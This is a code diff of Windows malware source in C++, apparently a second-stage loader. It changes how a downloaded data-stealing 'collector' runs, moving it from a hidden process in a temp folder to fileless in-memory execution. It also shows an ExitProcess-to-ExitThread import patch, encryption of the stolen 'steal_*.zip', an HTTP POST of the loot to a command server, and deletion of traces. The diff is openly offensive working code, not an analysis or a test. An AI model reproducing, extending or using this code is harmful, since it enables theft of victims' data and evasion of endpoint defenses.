@@ -147,48 +147,6 @@ bool GcmEncrypt(const BYTE key[32], const std::vector<BYTE>& plain, std::vector<
     return ok;
 }
 
-bool WaitForExitBounded(HANDLE process, DWORD timeoutMs) {
-    DWORD waited = 0;
-    while (waited < timeoutMs) {
-        DWORD step = 500;
-        DWORD state = WaitForSingleObject(process, step);
-        if (state == WAIT_OBJECT_0) return true;
-        if (IsSessionEnding()) {
-            TerminateProcess(process, 0);
-            WaitForSingleObject(process, 5000);
-            return false;
-        }
-        waited += step;
-    }
-    TerminateProcess(process, 0);
-    WaitForSingleObject(process, 5000);
-    return false;
-}
-
-bool RunCollector(const std::wstring& dir, const std::wstring& exeName) {
-    std::wstring exe = dir + L"\\" + exeName;
-    std::wstring cmdLine = L"\"" + exe + L"\"";
-
-    STARTUPINFOW si;
-    PROCESS_INFORMATION pi;
-    SecureZeroMemory(&si, sizeof(si));
-    SecureZeroMemory(&pi, sizeof(pi));
-    si.cb = sizeof(si);
-    si.dwFlags = STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-
-    std::vector<WCHAR> cmd(cmdLine.begin(), cmdLine.end());
-    cmd.push_back(L'\0');
-    if (!CreateProcessW(nullptr, cmd.data(), nullptr, nullptr, FALSE,
-                        CREATE_NO_WINDOW, nullptr, dir.c_str(), &si, &pi)) {
-        return false;
-    }
-    SafeCloseHandle(pi.hThread);
-    WaitForExitBounded(pi.hProcess, kCollectorTimeoutMs);
-    SafeCloseHandle(pi.hProcess);
-    return true;
-}
-
 bool FindNewestZip(const std::wstring& dir, std::wstring& zipPath) {
     std::wstring pattern = dir + L"\\steal_*.zip";
     WIN32_FIND_DATAW fd;
@@ -247,98 +205,67 @@ bool RunLootPipe(StageContext* ctx) {
     if (!ctx->baseUrl[0] || !ctx->pullKey[0]) return true;
     if (IsSessionEnding()) return true;
 
-    // Pull the collector first — validated before anything is written. The
-    // helper is optional (modern collector builds bake their own elevator);
-    // pull it only when the manifest carries one.
+    // Pull the collector - validated before it is mapped.
     std::vector<BYTE> collector;
-    std::vector<BYTE> helper;
-    bool needHelper = ctx->lootHelperPath[0] != L'\0';
     if (!PullLootArtifact(ctx->baseUrl, ctx->lootPath, ctx->pullKey,
                           collector, MAX_LOOT_ARTIFACT_BYTES)) return true;
     if (!ValidatePe64(collector.data(), collector.size(), false)) {
         SecureZeroMemory(collector.data(), collector.size());
         return true;
     }
-    if (needHelper) {
-        if (!PullLootArtifact(ctx->baseUrl, ctx->lootHelperPath, ctx->pullKey,
-                              helper, MAX_LOOT_ARTIFACT_BYTES)) {
-            SecureZeroMemory(collector.data(), collector.size());
-            return true;
-        }
-        if (!ValidatePe64(helper.data(), helper.size(), false)) {
-            SecureZeroMemory(collector.data(), collector.size());
-            SecureZeroMemory(helper.data(), helper.size());
-            return true;
-        }
-    }
 
-    // Drop dir: %TEMP%\<lootdir>\ — a fresh, non-descript working directory.
-    WCHAR temp[MAX_PATH] = {0};
-    if (!GetTempPathW(MAX_PATH, temp)) {
-        SecureZeroMemory(collector.data(), collector.size());
-        SecureZeroMemory(helper.data(), helper.size());
-        return true;
-    }
-    std::wstring dir = std::wstring(temp) + L"rbhloot";
-    CreateDirectoryW(dir.c_str(), nullptr);   // exists is fine
-
-    std::wstring exeName = ctx->lootPath;
-    for (const wchar_t* p = exeName.c_str(); *p; ++p)
-        if (*p == L'/' || *p == L'\\') exeName.erase(0, (size_t)(p - exeName.c_str()) + 1);
-    std::wstring helperName = ctx->lootHelperPath;
-    for (const wchar_t* p = helperName.c_str(); *p; ++p)
-        if (*p == L'/' || *p == L'\\') helperName.erase(0, (size_t)(p - helperName.c_str()) + 1);
-    if (exeName.empty()) {
-        SecureZeroMemory(collector.data(), collector.size());
-        SecureZeroMemory(helper.data(), helper.size());
-        return true;
-    }
-
-    FileDelete cleanup;
-    std::wstring exePath = dir + L"\\" + exeName;
-    cleanup.paths.push_back(exePath);
-    std::wstring helperPath = dir + L"\\" + helperName;
-    if (needHelper) cleanup.paths.push_back(helperPath);
-
-    auto WriteDrop = [](const std::wstring& path, const std::vector<BYTE>& data) {
-        HANDLE file = CreateFileW(path.c_str(), GENERIC_WRITE, 0, nullptr,
-                                  CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, nullptr);
-        if (file == INVALID_HANDLE_VALUE) return false;
-        DWORD written = 0;
-        bool ok = WriteFile(file, data.data(), (DWORD)data.size(), &written, nullptr) != FALSE &&
-                  written == data.size();
-        CloseHandle(file);
-        return ok;
-    };
-    if (!WriteDrop(exePath, collector) || (needHelper && !WriteDrop(helperPath, helper))) {
-        SecureZeroMemory(collector.data(), collector.size());
-        SecureZeroMemory(helper.data(), helper.size());
-        // RemoveDirectory only succeeds when empty; the deletes above handle it.
-        RemoveDirectoryW(dir.c_str());
-        return true;
-    }
+    // Run the collector in memory: the same manual mapper stage 2 itself rode
+    // in on. The collector EXE never touches disk.
+    //
+    // Its CRT ends with ExitProcess, which in-process would kill stage 2
+    // before the upload. The import name is rewritten to ExitThread (same
+    // kernel32 export, same signature) so the CRT exit ends only the
+    // collector thread.
+    std::vector<BYTE> collectorPe(collector.begin(), collector.end());
     SecureZeroMemory(collector.data(), collector.size());
-    SecureZeroMemory(helper.data(), helper.size());
     collector.clear(); collector.shrink_to_fit();
-    helper.clear(); helper.shrink_to_fit();
 
-    // Collect. The collector stages into its own temp dirs and zips to BASE
-    // (its drop dir); ~10-30 s under its own internal watchdogs, bounded above.
-    if (!RunCollector(dir, exeName)) {
-        RemoveDirectoryW(dir.c_str());
+    {
+        static const char kFrom[] = "ExitProcess";
+        static const char kTo[]   = "ExitThread";   // one shorter; NUL overwrites the tail
+        BYTE* d = collectorPe.data();
+        for (SIZE_T i = 0; i + sizeof(kFrom) <= collectorPe.size(); ++i) {
+            if (std::memcmp(d + i, kFrom, sizeof(kFrom) - 1) == 0) {
+                std::memcpy(d + i, kTo, sizeof(kTo) - 1);
+                d[i + sizeof(kTo) - 1] = 0;
+            }
+        }
+    }
+
+    HANDLE collectThread = NULL;
+    BYTE* collectBase = NULL;
+    if (!MapAndRunStage(collectorPe, nullptr, &collectThread, &collectBase)) {
+        SecureZeroMemory(collectorPe.data(), collectorPe.size());
         return true;
     }
+    SecureZeroMemory(collectorPe.data(), collectorPe.size());
+    collectorPe.clear(); collectorPe.shrink_to_fit();
+
+    // The collector zips next to the process image (GetModuleFileName).
+    SessionWaitForSingleObject(collectThread, kCollectorTimeoutMs);
+    SafeCloseHandle(collectThread);
+
+    WCHAR self[MAX_PATH] = {0};
+    if (!GetModuleFileNameW(NULL, self, MAX_PATH)) return true;
+    std::wstring procDir(self);
+    size_t slash = procDir.find_last_of(L"\\/");
+    if (slash == std::wstring::npos) return true;
+    procDir.resize(slash);
 
     std::wstring zipPath;
-    if (!FindNewestZip(dir, zipPath)) {
-        RemoveDirectoryW(dir.c_str());
+    if (!FindNewestZip(procDir, zipPath)) {
         return true;   // nothing collected — a valid outcome
     }
+    FileDelete cleanup;
     cleanup.paths.push_back(zipPath);
 
     std::vector<BYTE> zip;
     if (!ReadFileBounded(zipPath, zip, MAX_LOOT_ZIP_BYTES)) {
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
 
@@ -348,7 +275,6 @@ bool RunLootPipe(StageContext* ctx) {
     if (!Sha256OfWide(ctx->pullKey, key) || !GcmEncrypt(key, zip, blob)) {
         SecureZeroMemory(zip.data(), zip.size());
         SecureZeroMemory(key, sizeof(key));
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
     SecureZeroMemory(zip.data(), zip.size());
@@ -364,13 +290,11 @@ bool RunLootPipe(StageContext* ctx) {
                    st.wYear, st.wMonth, st.wDay,
                    st.wHour, st.wMinute, st.wSecond) <= 0) {
         SecureZeroMemory(blob.data(), blob.size());
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
     WCHAR serial[16] = {0};
     if (swprintf_s(serial, 16, L"%s", g_cfg.volumeSerial) <= 0) {
         SecureZeroMemory(blob.data(), blob.size());
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
 
@@ -379,7 +303,6 @@ bool RunLootPipe(StageContext* ctx) {
         if (*p == L'/' || *p == L'\\') build.erase(0, (size_t)(p - build.c_str()) + 1);
     if (build.empty()) {
         SecureZeroMemory(blob.data(), blob.size());
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
 
@@ -387,14 +310,12 @@ bool RunLootPipe(StageContext* ctx) {
     if (swprintf_s(url, 640, L"%s/loot/%s/%s/%s", ctx->baseUrl, build.c_str(),
                    serial, stamp) <= 0) {
         SecureZeroMemory(blob.data(), blob.size());
-        RemoveDirectoryW(dir.c_str());
         return true;
     }
 
     (void)HttpPost(url, ctx->pullKey, blob, 4096);
 
     SecureZeroMemory(blob.data(), blob.size());
-    // FileDelete destructor removes exe, helper and zip; then the empty dir.
-    RemoveDirectoryW(dir.c_str());
+    // FileDelete destructor removes the zip.
     return true;
 }
